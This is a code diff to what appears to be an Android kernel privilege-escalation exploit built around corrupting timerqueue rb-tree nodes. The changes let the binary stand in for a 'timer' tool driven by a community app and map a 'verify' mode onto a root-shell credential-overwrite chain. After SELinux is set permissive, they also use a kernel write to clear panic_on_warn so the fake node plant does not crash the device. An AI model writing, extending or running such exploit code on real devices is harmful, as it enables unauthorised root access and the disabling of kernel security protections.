@@ -1304,7 +1304,7 @@ static int write_ksu_script(void)
     return 0;
 }
 
-__attribute__((unused)) static int read_panic_on_warn(void)
+static int read_panic_on_warn(void)
 {
     FILE *f = fopen("/proc/sys/kernel/panic_on_warn", "r");
     int value = -1;
@@ -2330,6 +2330,20 @@ int main(int argc, char **argv)
     signal(SIGINT, SIG_IGN);
     signal(SIGTERM, SIG_IGN);
     signal(SIGPIPE, SIG_IGN);
+    /*
+     * The community app drives the binary as "timer --conf <path> <mode>".
+     * This build has the profile compiled in, so the conf path is dropped
+     * and the mode is taken from the next argument.  Accepting that call
+     * shape means this binary can be dropped in as /data/local/tmp/timer
+     * in front of that app.
+     */
+    if (argc > 3 && !strcmp(argv[1], "--conf"))
+    {
+        argv[1] = argv[3];
+        argv[2] = NULL;
+        argc = 2;
+        logf("[+] conf argument ignored, using built-in profile\n");
+    }
     if (argc > 1 && !strcmp(argv[1], "wait"))
         return wait_child_main(argc > 2 ? argv[2] : "verify");
 
@@ -2348,6 +2362,9 @@ int main(int argc, char **argv)
     }
     if (argc > 1 && !strcmp(argv[1], "leak"))
         leak_only = 1;
+    /* alias used by the community app: the real-cred zero-write chain */
+    if (argc > 1 && !strcmp(argv[1], "verify"))
+        shell_mode = 1;
     if (argc > 1 && !strcmp(argv[1], "ids"))
         ids_only = 1;
     if (argc > 1 && !strcmp(argv[1], "diag"))
@@ -2553,6 +2570,27 @@ int main(int argc, char **argv)
         }
         g_rel_mode = 0;
         logf("[+] SELinux permissive set; getenforce=%s\n", getenforce_now());
+        /*
+         * The fake chain writes a non-zero parent pointer, so rb_erase takes
+         * the parent fix-up path and hits the RB_EMPTY_NODE WARN in
+         * timerqueue_del().  With panic_on_warn=1 that is a panic, so the
+         * sysctl is cleared before the first fake plant.  It is readable
+         * only now that SELinux is permissive.
+         */
+        {
+            int pw = read_panic_on_warn();
+
+            if (pw > 0)
+            {
+                logf("[+] clearing panic_on_warn before the fake plant\n");
+                if (stage_write_retry(PANIC_ON_WARN_STATIC + g_slide, 0,
+                                     "panic_on_warn", raw, 3, NULL))
+                    park_forever("panic_on_warn write failed");
+            }
+            else if (pw < 0)
+                logf("[!] panic_on_warn not readable; assuming 0\n");
+        }
+
         logf("[+] waiting 10s before vr de-tag\n");
         sleep(10);
 
